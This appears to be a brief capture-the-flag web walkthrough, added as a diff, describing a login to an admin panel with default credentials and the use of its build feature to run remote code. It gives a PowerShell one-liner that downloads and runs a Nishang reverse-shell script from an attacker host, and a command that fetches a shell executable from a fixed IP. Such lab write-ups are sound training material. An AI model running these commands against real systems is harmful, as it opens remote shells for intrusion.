@@ -1,0 +1,3 @@
+#ctf #web 
+
+The site has an admin panel on the port 8080, the credentials are admin:admin. After we logged in, we go to our project or create one, and run a code remotely. In case of a power-shell, we use the code `powershell iex (New-Object Net.WebClient).DownloadString('http://your-ip:your-port/Invoke-PowerShellTcp.ps1');Invoke-PowerShellTcp -Reverse -IPAddress your-ip -Port your-port`.  We have to host a server with the file given, and a listener. (https://github.com/samratashok/nishang/blob/master/Shells/Invoke-PowerShellTcp.ps1) we apply it via the controls, and build it. From now, we should get a reverse shell. Generate a virus and download it `powershell "(New-Object System.Net.WebClient).Downloadfile('http://10.8.161.153:8000/shell.exe','shell.exe')"`
